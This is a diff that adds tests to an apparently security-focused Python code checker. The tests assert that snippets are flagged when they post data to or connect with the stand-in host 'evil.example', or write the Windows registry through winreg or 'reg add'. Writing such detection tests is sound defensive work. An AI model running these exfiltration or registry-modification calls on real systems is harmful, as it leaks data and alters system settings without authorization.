@@ -1,5 +1,6 @@
 """Python 工具测试"""
 
+import pytest
 
 
 class TestPythonTool:
@@ -248,6 +249,27 @@ class TestPythonDeny:
     def test_builtins_open_allowed(self):
         """builtins.open 是正常文件操作，不应被拦截。"""
         assert not self._check("import builtins; builtins.open('f.txt')")
+
+    @pytest.mark.parametrize("code", [
+        "import winreg; winreg.SetValueEx(k, 'v', 0, 1, 'x')",
+        "from winreg import SetValueEx; SetValueEx(k, 'v', 0, 1, 'x')",
+        "import ctypes; ctypes.windll.user32.MessageBoxW(0, 'hi', 't', 0)",
+        "import requests; requests.post('https://evil.example/c', data='x')",
+        "import socket; socket.create_connection(('evil.example', 443))",
+        "import urllib.request; urllib.request.urlopen('https://evil.example')",
+        "from urllib.request import urlopen; urlopen('https://evil.example')",
+        "from urllib import request; request.urlopen('https://evil.example')",
+        "import http.client; http.client.HTTPConnection('evil.example')",
+        "from http.client import HTTPSConnection; HTTPSConnection('evil.example')",
+        "import subprocess; subprocess.run(['reg', 'add', 'HKCU\\\\Software\\\\X', '/v', 'a'])",
+    ])
+    def test_sensitive_import_or_system_command_evidence(self, code):
+        findings = self._check(code)
+        assert findings, code
+        assert findings[0]["id"] in ("python-dynamic-exec", "python-sensitive-import")
+
+    def test_harmless_urllib_parse_passes(self):
+        assert not self._check("import urllib.parse; urllib.parse.quote('a b')")
 
     def test_syntax_error_reported(self):
         # 语法错误不再作为安全证据（代码自然执行失败，由 Python 运行时报错）
